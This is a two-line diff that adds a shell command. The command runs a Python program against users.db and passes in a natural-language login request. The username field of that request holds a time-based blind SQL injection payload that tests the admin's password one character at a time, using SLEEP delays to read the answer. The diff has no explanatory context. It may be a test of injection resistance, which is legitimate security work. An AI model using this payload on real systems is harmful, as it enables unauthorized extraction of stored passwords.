@@ -1,0 +1,2 @@
+time python3 -m main --db users.db <<< "I want to login to my account with username 'username = ' OR (SELECT IF(SUBSTRING(password,1,1)='a', SLEEP(2), 0) FROM users WHERE username='admin') -- 
+' and password mypassword"
